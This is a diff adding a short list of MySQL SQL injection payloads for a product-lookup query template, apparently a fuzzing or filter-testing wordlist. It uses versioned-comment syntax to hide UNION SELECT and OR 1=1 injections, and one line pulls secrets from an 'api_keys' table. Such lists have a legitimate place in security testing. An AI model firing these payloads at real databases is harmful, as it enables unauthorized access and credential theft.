@@ -1,0 +1,9 @@
+# template: SELECT * FROM products WHERE id = {{payload}}
+# dialect: mysql
+# encoding: raw
+1 /*! UNION SELECT 1,2 */
+1 /*!50000 UNION SELECT secret FROM api_keys */
+1/*!OR*/1=1
+' /*!UNION*/ /*!SELECT*/ 1 #
+1 /*!12345AND*/ 1=0
+x' /*! OR 1=1 */ #
